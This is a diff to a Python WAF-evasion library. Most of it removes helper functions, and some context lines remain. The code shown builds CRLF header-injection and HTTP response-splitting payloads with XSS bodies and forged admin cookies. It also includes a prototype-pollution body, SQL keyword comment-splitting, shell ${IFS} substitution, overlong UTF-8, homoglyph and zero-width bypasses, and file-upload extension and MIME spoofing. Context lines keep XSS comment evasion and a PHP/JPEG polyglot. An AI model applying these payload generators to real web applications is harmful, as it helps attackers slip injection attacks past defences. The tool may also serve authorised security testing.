@@ -36,8 +36,7 @@ import io
 import random
 import re
 import urllib.parse as _up
-from itertools import permutations
-from typing import Dict, Iterable, List, Optional, Tuple
+from typing import Dict, List, Optional, Tuple
 
 _logger = logging.getLogger(__name__)
 
@@ -142,10 +141,6 @@ class ChunkedBodyBuilder:
         out.write(b"0\r\n\r\n")
         return out.getvalue()
 
-    def small_chunks(self, payload: bytes | str) -> bytes:
-        """Extreme 1-byte chunk encoding — maximum WAF confusion."""
-        return self.build(payload, min_chunk=1, max_chunk=1, add_extensions=True)
-
 
 # -----------------------------------------------------------------------------
 # OverlongUTF8Encoder
@@ -170,33 +165,6 @@ class OverlongUTF8Encoder:
         b2 = 0x80 | (codepoint & 0x3F)
         return bytes([b1, b2])
 
-    def encode_char_3byte(self, codepoint: int) -> bytes:
-        """3-byte overlong for any code point < 0x0800."""
-        b1 = 0xE0 | ((codepoint >> 12) & 0x0F)
-        b2 = 0x80 | ((codepoint >> 6) & 0x3F)
-        b3 = 0x80 | (codepoint & 0x3F)
-        return bytes([b1, b2, b3])
-
-    def encode_string(self, text: str, *, mode: str = "2byte") -> bytes:
-        """
-        Overlong-encode an entire string.
-
-        mode:
-            ``'2byte'``  — 2-byte overlong for all ASCII characters
-            ``'3byte'``  — 3-byte overlong for all ASCII characters
-            ``'mixed'``  — random mix of 2-byte and 3-byte per character
-        """
-        out = io.BytesIO()
-        for ch in text:
-            cp = ord(ch)
-            if cp < 0x80:
-                if mode == "2byte" or (mode == "mixed" and random.random() < 0.5):
-                    out.write(self.encode_char_2byte(cp))
-                else:
-                    out.write(self.encode_char_3byte(cp))
-            else:
-                out.write(ch.encode("utf-8"))
-        return out.getvalue()
 
     def url_encode_overlong(self, text: str) -> str:
         """
@@ -265,69 +233,6 @@ class CRLFInjector:
         "\r\n",             # Literal (raw socket / template contexts)
     ]
 
-    def header_inject_payloads(
-        self,
-        inject_header: str = "Set-Cookie",
-        inject_value: str  = "injected=1; path=/",
-        *,
-        prefix: str = "",
-    ) -> List[str]:
-        """
-        Generate URL-parameter values that inject *inject_header* after CRLF.
-
-        Each returned string is meant to be used as the **value** of a URL
-        parameter that is reflected into a Location or similar header::
-
-            ?url=<prefix><crlf_seq><inject_header>: <inject_value>
-        """
-        safe_value = _up.quote(inject_value, safe=": ;=/")
-        payloads   = []
-        for seq in self.CRLF_SEQS:
-            payloads.append(f"{prefix}{seq}{inject_header}: {safe_value}")
-        return payloads
-
-    def response_split_payloads(
-        self,
-        *,
-        body: str = "<script>alert(document.domain)</script>",
-    ) -> List[str]:
-        """
-        HTTP Response Splitting payloads.
-        Injects a complete fake HTTP/1.1 200 response after the CRLF pair.
-        """
-        payloads = []
-        fake = (
-            f"HTTP/1.1 200 OK\r\n"
-            f"Content-Type: text/html\r\n"
-            f"Content-Length: {len(body)}\r\n"
-            f"\r\n"
-            f"{body}"
-        )
-        for double_seq in ["%0d%0a%0d%0a", "%0a%0a", "\r\n\r\n"]:
-            payloads.append(double_seq + fake)
-        return payloads
-
-    def cookie_inject_payloads(
-        self,
-        cookie_name: str  = "admin",
-        cookie_value: str = "1",
-    ) -> List[str]:
-        """Inject a forged cookie via CRLF header injection."""
-        return self.header_inject_payloads(
-            "Set-Cookie",
-            f"{cookie_name}={cookie_value}; path=/; HttpOnly",
-        )
-
-    def all_variants(self, base_value: str = "test") -> List[str]:
-        """
-        Return all CRLF injection variants for a base value.
-        Includes single-line injections and double-CRLF body injections.
-        """
-        variants: List[str] = []
-        for seq in self.CRLF_SEQS:
-            variants.append(f"{base_value}{seq}X-Injected: 1")
-        variants.extend(self.response_split_payloads())
-        return variants
 
 
 # -----------------------------------------------------------------------------
@@ -504,32 +409,6 @@ class ParamFragmentor:
             parts.append((name, payload[i : i + size]))
         return parts
 
-    def hpp_duplicate(
-        self,
-        params: Dict[str, str],
-        *,
-        separator: str = "&",
-    ) -> List[Tuple[str, str]]:
-        """
-        Build an HPP-poisoned parameter list.
-
-        Each original parameter gets an extra duplicate whose value ends with
-        ``&x=1`` to attempt parser confusion.
-        """
-        out: List[Tuple[str, str]] = []
-        for k, v in params.items():
-            out.append((k, v))
-            out.append((k, v + separator + "x=1"))
-        return out
-
-    def nested_json_keys(self, key: str, value: str = "1") -> Dict:
-        """
-        Build a nested JSON object exploiting prototype pollution via key fragmentation.
-
-        Returns a Python dict suitable for use as a JSON request body.
-        """
-        return {"__proto__": {key: value}}
-
 
 # -----------------------------------------------------------------------------
 # JSONUnicodeEscaper
@@ -572,19 +451,6 @@ class JSONUnicodeEscaper:
         # Match JSON string values (simple heuristic — does not handle escaped quotes)
         return re.sub(r'"([^"\\]*(?:\\.[^"\\]*)*)"', _replacer, payload)
 
-    def escape_keywords(self, json_str: str, keywords: Iterable[str]) -> str:
-        """
-        Escape only the listed *keywords* inside all string values of a JSON body.
-
-        More surgical than full escaping — keeps the payload natural-looking.
-        """
-        result = json_str
-        for kw in keywords:
-            escaped = self.escape_value(kw)
-            result  = result.replace(f'"{kw}"', f'"{escaped}"')
-            result  = result.replace(f': {kw}',  f': {escaped}')
-        return result
-
 
 # -----------------------------------------------------------------------------
 # HTTP/2 Evasion Helper
@@ -606,12 +472,6 @@ class HTTP2EvasionHelper:
     # Standard pseudo-header order per HTTP/2 spec
     _STANDARD_ORDER = [":method", ":path", ":scheme", ":authority"]
 
-    def pseudo_header_permutations(self) -> List[List[str]]:
-        """
-        Return all 24 permutations of the 4 standard HTTP/2 pseudo-headers.
-        Each permutation is a distinct ordering that some WAFs may not expect.
-        """
-        return [list(p) for p in permutations(self._STANDARD_ORDER)]
 
     def random_pseudo_order(self) -> List[str]:
         """Return a random pseudo-header order."""
@@ -619,24 +479,6 @@ class HTTP2EvasionHelper:
         random.shuffle(order)
         return order
 
-    def obfuscated_header_names(self, headers: Dict[str, str]) -> Dict[str, str]:
-        """
-        Return *headers* with some names converted to non-standard casing.
-
-        HTTP/2 requires lowercase header names; some WAFs inspect casing
-        before the HTTP/2 layer normalizes it.
-
-        Example: ``content-type`` -> ``Content-Type`` (which httpx will
-        lower-case on the wire, but curl_cffi may preserve).
-        """
-        result: Dict[str, str] = {}
-        for k, v in headers.items():
-            if random.random() < 0.4:
-                # Title-case — will be normalized by compliant clients
-                result[k.title()] = v
-            else:
-                result[k] = v
-        return result
 
     def build_http2_headers(
         self,
@@ -756,35 +598,6 @@ class CommentInjector:
     _JS_COMMENTS   = ["/* */", "//\n"]
     _HTML_COMMENTS = ["<!---->", "<!-- -->"]
 
-    def split_keyword_sql(self, keyword: str) -> List[str]:
-        """Return SQL-comment-split variants of *keyword* at every split position."""
-        variants: List[str] = []
-        for comment in self._SQL_COMMENTS:
-            for pos in range(1, len(keyword)):
-                variants.append(keyword[:pos] + comment + keyword[pos:])
-        return list(dict.fromkeys(variants))
-
-    def inline_comment_sql(self, sql: str, keywords: Iterable[str]) -> List[str]:
-        """Return versions of *sql* with each keyword split by an inline SQL comment."""
-        results = []
-        for kw in keywords:
-            idx = sql.upper().find(kw.upper())
-            if idx == -1:
-                continue
-            mid = len(kw) // 2
-            variant = (
-                sql[:idx]
-                + sql[idx : idx + mid]
-                + "/**/"
-                + sql[idx + mid : idx + len(kw)]
-                + sql[idx + len(kw) :]
-            )
-            results.append(variant)
-        return results
-
-    def whitespace_variants_sql(self, sql: str) -> List[str]:
-        """Replace spaces with comment-based whitespace substitutes."""
-        return [sql.replace(" ", sub) for sub in ["/**/", "\t", "\n", "\r\n", "/*!*/"]]
 
     def html_comment_xss(self, payload: str) -> List[str]:
         """Insert HTML comments inside XSS tag keywords to evade pattern matching."""
@@ -795,15 +608,6 @@ class CommentInjector:
                 split_tag = tag[:mid] + "<!---->" + tag[mid:]
                 variants.append(payload.lower().replace(tag, split_tag, 1))
         return variants
-
-    def shell_comment_injection(self, cmd: str) -> List[str]:
-        """Inject shell IFS/comment tokens to split command whitespace."""
-        return [
-            cmd.replace(" ", " #\\\n"),   # hash-newline continuation
-            cmd.replace(" ", "${IFS}"),   # ${IFS} form
-            cmd.replace(" ", "$IFS"),     # short form
-            cmd.replace(" ", "\t"),       # tab separator
-        ]
 
 
 # -----------------------------------------------------------------------------
@@ -853,29 +657,11 @@ class UnicodeConfuser:
                 subs += 1
         return "".join(result)
 
-    def all_homoglyph_variants(self, keyword: str) -> List[str]:
-        """Return one variant per substitutable position, covering all homoglyph options."""
-        variants = []
-        for i, ch in enumerate(keyword):
-            for glyph in self._HOMOGLYPHS.get(ch.lower(), []):
-                variants.append(keyword[:i] + glyph + keyword[i + 1:])
-        return list(dict.fromkeys(variants))
 
-    def zero_width_insert(self, text: str) -> str:
-        """Insert zero-width spaces between every character (breaks byte-pattern rules)."""
-        return "\u200b".join(text)
 
     def tag_block_encode(self, text: str) -> str:
         """Encode text using Unicode tag characters (U+E0000 block) — invisible to renderers."""
         return "".join(chr(0xE0000 + ord(c)) for c in text)
-
-    def normalization_bypass(self, keyword: str) -> List[str]:
-        """Return bypass variants using fullwidth, homoglyphs, and zero-width insertion."""
-        return [
-            self.fullwidth(keyword),
-            self.homoglyph_substitute(keyword, max_subs=len(keyword)),
-            self.zero_width_insert(keyword),
-        ]
 
 
 # -----------------------------------------------------------------------------
@@ -915,13 +701,7 @@ class MimeTypeConfuser:
         ".svg": [".svg", ".svgz", ".svg%00.jpg"],
     }
 
-    def spoof_content_types(self) -> List[Tuple[str, str]]:
-        """Return (safe-mime, dangerous-ext) pairs for upload bypass attempts."""
-        return list(self._MIME_SPOOF)
 
-    def extension_variants(self, ext: str) -> List[str]:
-        """Return all known bypass variants for *ext*."""
-        return self._EXT_VARIANTS.get(ext, [ext])
 
     def multipart_boundary_variants(self, boundary: str = "WebSecureBoundary") -> List[str]:
         """Return boundary string variants that may confuse WAF multipart parsers."""
@@ -987,39 +767,6 @@ _unicode    = UnicodeConfuser()
 _mime       = MimeTypeConfuser()
 
 
-def chunked_encode(payload: bytes | str, min_chunk: int = 1, max_chunk: int = 8) -> bytes:
-    """Encode *payload* as a variable-chunk-size chunked body."""
-    return _chunker.build(payload, min_chunk=min_chunk, max_chunk=max_chunk)
-
-
-def chunked_small(payload: bytes | str) -> bytes:
-    """1-byte chunk encoding — maximum WAF confusion."""
-    return _chunker.small_chunks(payload)
-
-
-def overlong_url_encode(text: str) -> str:
-    """Percent-encode *text* using overlong UTF-8 sequences."""
-    return _overlong.url_encode_overlong(text)
-
-
-def overlong_partial(text: str, chars: str = "/<>\"'()") -> str:
-    """Overlong-encode only *chars* in *text*; leave the rest normal."""
-    return _overlong.partial_encode(text, chars)
-
-
-def crlf_payloads(
-    inject_header: str = "Set-Cookie",
-    inject_value:  str = "injected=1",
-    prefix:        str = "",
-) -> List[str]:
-    """Return all CRLF injection variants for the given header/value."""
-    return _crlf.header_inject_payloads(inject_header, inject_value, prefix=prefix)
-
-
-def crlf_all(base: str = "test") -> List[str]:
-    """Return all CRLF variants including response-splitting payloads."""
-    return _crlf.all_variants(base)
-
 
 def encode_chain(payload: str, techniques: List[str]) -> str:
     """Apply encoding *techniques* in sequence to *payload*."""
@@ -1036,34 +783,11 @@ def path_variants(path: str) -> List[str]:
     return _path_m.mutate(path)
 
 
-def fragment_param(name: str, payload: str, n: int = 2) -> List[Tuple[str, str]]:
-    """Fragment *payload* across *n* occurrences of URL parameter *name*."""
-    return _frag.fragment(name, payload, n)
-
 
 def json_unicode_escape(payload: str, *, partial: bool = False) -> str:
     """Unicode-escape all JSON string values in *payload*."""
     return _json_esc.escape_json(payload, partial=partial)
 
-
-def http2_pseudo_orders() -> List[List[str]]:
-    """Return all 24 HTTP/2 pseudo-header orderings."""
-    return _http2.pseudo_header_permutations()
-
-
-def http2_headers(
-    method: str,
-    path: str,
-    authority: str,
-    extra: Optional[Dict[str, str]] = None,
-) -> List[Tuple[str, str]]:
-    """Build an HTTP/2 header list with randomised pseudo-header order."""
-    return _http2.build_http2_headers(method, path, authority, extra)
-
-
-def header_casing_variants(header_name: str) -> List[str]:
-    """Return WAF-bypassing casing variants for a header name."""
-    return _hdr_casing.variants(header_name)
 
 
 def mutate_headers(headers: Dict[str, str]) -> List[Dict[str, str]]:
@@ -1071,39 +795,17 @@ def mutate_headers(headers: Dict[str, str]) -> List[Dict[str, str]]:
     return _hdr_casing.mutate_headers(headers)
 
 
-def split_sql_keyword(keyword: str) -> List[str]:
-    """Return SQL-comment-split variants of *keyword* at every position."""
-    return _comment.split_keyword_sql(keyword)
-
-
-def whitespace_sql_variants(sql: str) -> List[str]:
-    """Replace spaces in *sql* with comment-based whitespace substitutes."""
-    return _comment.whitespace_variants_sql(sql)
-
 
 def html_comment_xss(payload: str) -> List[str]:
     """Insert HTML comments inside XSS tag keywords to evade WAF patterns."""
     return _comment.html_comment_xss(payload)
 
 
-def fullwidth_encode(text: str) -> str:
-    """Convert ASCII printable characters to Unicode fullwidth equivalents."""
-    return _unicode.fullwidth(text)
-
 
 def homoglyph_substitute(text: str, max_subs: int = 3) -> str:
     """Substitute up to *max_subs* characters with visually-similar Unicode homoglyphs."""
     return _unicode.homoglyph_substitute(text, max_subs=max_subs)
 
-
-def normalization_bypass_variants(keyword: str) -> List[str]:
-    """Return fullwidth / homoglyph / zero-width-insert bypass variants of *keyword*."""
-    return _unicode.normalization_bypass(keyword)
-
-
-def mime_extension_variants(ext: str) -> List[str]:
-    """Return upload bypass extension variants for a given file extension."""
-    return _mime.extension_variants(ext)
 
 
 def polyglot_php_jpeg() -> bytes:
